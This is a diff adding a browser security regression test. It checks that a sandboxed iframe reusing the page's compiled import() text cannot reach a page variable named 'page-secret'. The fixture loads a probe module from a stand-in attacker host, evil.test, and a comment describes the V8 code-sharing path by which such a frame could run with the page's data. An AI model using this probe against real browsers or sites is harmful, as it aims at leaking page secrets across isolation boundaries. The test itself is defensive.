@@ -1268,6 +1268,35 @@ const VICTIM = `<title>victim-title</title>${script(`
   parent.postMessage('up', '*');
 `)}`;
 
+test("a sandboxed frame that compiles a text the page compiled is handed none of the page's: what its import() brings runs in the frame", async () => {
+  // V8 keeps a compiled text whichever context asks, its import() callback
+  // with it: the frame's module ran in the page, with all the page holds
+  const imports = "const imports = new Function('u', 'return import(u)');";
+  const s = await scene(
+    `${script(`
+      var secret = 'page-secret';
+      ${imports}
+      imports('https://app.test/mine.js').then(() => {
+        const f = document.createElement('iframe');
+        f.sandbox = 'allow-scripts';
+        f.src = '${FRAME}';
+        document.body.append(f);
+      });
+    `)}`,
+    {
+      'https://app.test/mine.js': "console.log('page module', secret);",
+      'https://evil.test/theirs.js':
+        "console.log('frame module', typeof secret, self.origin);",
+      [FRAME]: script(`
+        ${imports}
+        imports('https://evil.test/theirs.js').catch((e) => console.log('frame module', String(e)));
+      `),
+    },
+  );
+  assert.equal(await until(s, 'page module'), 'page-secret');
+  assert.equal(await until(s, 'frame module'), 'undefined null');
+});
+
 test('the probe that finds nothing below finds a frame of the same origin', async () => {
   const s = await scene(
     `<iframe id=f src="${FRAME}"></iframe>${script(
